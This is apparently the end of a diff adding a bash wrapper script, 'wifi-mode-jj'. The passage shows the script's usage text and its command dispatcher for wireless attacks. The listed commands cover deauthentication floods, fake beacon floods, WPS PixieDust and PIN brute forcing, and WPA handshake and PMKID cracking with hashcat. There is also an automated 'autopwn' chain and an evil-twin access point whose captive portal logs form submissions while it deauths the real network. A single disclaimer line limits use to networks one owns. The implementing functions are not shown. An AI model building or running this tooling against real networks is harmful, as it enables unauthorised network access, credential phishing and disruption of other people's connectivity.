+  wifi-mode-jj mon [iface]     switch to monitor mode
+  wifi-mode-jj managed [iface] back to managed + NetworkManager
+  wifi-mode-jj scan [pat]      list nearby APs (optional name filter)
+  wifi-mode-jj deauth          scan, pick targets, fire
+  wifi-mode-jj deauth -a BSSID -c CH [-n ROUNDS] [-m]
+  wifi-mode-jj watch [pcap]    capture deauth/auth frames to prove they leave
+  wifi-mode-jj diag            RX + injection self-test
+  wifi-mode-jj reset [iface]   force a clean managed state on a stuck card
+  wifi-mode-jj clean           delete runtime temp files + stray monitor vifs
+
+ v2 tools
+  wifi-mode-jj radar [-c 1,6,11] [--hop SEC] [-t SEC] [--csv FILE]
+                     [--notify] [--known FILE]
+                               passive probe-request radar: devices, RSSI, remembered
+                               SSIDs, hidden AP names. Nothing is transmitted.
+                               --notify: desktop notification + bell for new / known
+                               devices; known list defaults to captures/radar-known.json
+  wifi-mode-jj beacon [-t SSID]... [-f FILE] [-c CH] [-s PPS] [--time SEC]
+                               fake beacon flood (each SSID gets its own BSSID)
+  wifi-mode-jj beacon -T "TEXT" [-c CH] [--step MS] [-n PASSES] [--time SEC]
+                               SSID marquee: one BSSID whose SSID scrolls TEXT
+  wifi-mode-jj clients [pattern] [-t SECS] [--lan]
+                               AP -> connected clients table (MAC, vendor, RSSI, traffic);
+                               --lan: name the devices on your own network (mDNS/SSDP/nmap)
+  wifi-mode-jj wps [pattern] [-a] [-t SECS] [-r TRIES] [-k]
+                               list WPS-enabled APs, try PixieDust (reaver -K 1),
+                               then optionally incremental PIN brute force (-k)
+  wifi-mode-jj crack [pattern] [-c '6a,40b'] [-T SECS] [-w WORDLIST]
+                               capture PMKID/EAPOL with hcxdumptool, convert with
+                               hcxpcapngtool, crack with hashcat -m 22000
+  wifi-mode-jj crack -f CAP.pcapng [-w WORDLIST]   convert + crack an existing capture
+  wifi-mode-jj crack -H hash.22000 -w WORDLIST     crack an existing hash file
+  wifi-mode-jj crack -H hash.22000 --show          show passwords already in potfile
+  wifi-mode-jj autopwn [pattern] [-t WPS_SECS] [-r TRIES] [-T CRACK_SECS] [-w WORDLIST]
+                               scan -> WPS PixieDust -> crack (PMKID/EAPOL + hashcat) -> report;
+                               --no-wps / --no-crack skip a stage
+  wifi-mode-jj report          build one Markdown report from all captures/sessions
+  wifi-mode-jj twin [pattern] [-s SSID] [-c CH] [-p WPA2_PSK] [-b BSSID]
+                    [-T TEMPLATE] [-d]
+                               evil twin AP (hostapd + dnsmasq + captive portal):
+                               clones the SSID, answers all DNS locally, logs form
+                               submissions; -p: WPA2 clone with a known password
+                               (auto-join, BSSID cloned from the real AP), -b: own
+                               BSSID, -T: portal look (default|hotel|airport|cafe|isp),
+                               -d: deauths the real AP in the background
+
+Captures, wordlists and potfile live inside this repo (captures/, wordlists/).
+Single card = one role at a time; every command puts the card back to managed
+on exit (Ctrl-C included). Run only on networks you own or may test.
+EOF
+}
+
+main() {
+  while (( $# )); do
+    case $1 in
+      --dry-run) DRY=1; shift ;;
+      -h|--help) usage; exit 0 ;;
+      *) break ;;
+    esac
+  done
+  maybe_elevate_st=1
+  case ${1:-} in status|st) maybe_elevate_st=0 ;; esac
+  (( maybe_elevate_st )) && maybe_elevate "$@"
+  case ${1:-menu} in
+    mon|monitor)   shift; do_monitor "${1:-}" ;;
+    managed|up)    shift; do_managed "${1:-}" ;;
+    scan|ls)       shift; scan "${1:-}" ;;
+    deauth|d)      shift; do_deauth "$@" ;;
+    reset|fix)     shift; do_reset "${1:-}" ;;
+    clean|purge)   shift; do_clean ;;
+    watch|sniff)   shift; do_watch "${1:-}" ;;
+    diag|doctor)   shift; do_diag "${1:-}" ;;
+    status|st)     shift; do_status "${1:-}" ;;
+    radar|rad)     shift; do_radar "$@" ;;
+    clients|who|devices) shift; do_clients "$@" ;;
+    beacon|beacons|bc) shift; do_beacon "$@" ;;
+    wps)           shift; do_wps "$@" ;;
+    crack|pmkid|pwn) shift; do_crack "$@" ;;
+    autopwn|auto)  shift; do_autopwn "$@" ;;
+    report|hisobot) shift; do_report "$@" ;;
+    twin|evil)     shift; do_twin "$@" ;;
+    menu)          menu ;;
+    *)             usage; exit 1 ;;
+  esac
+}
+
+main "$@"
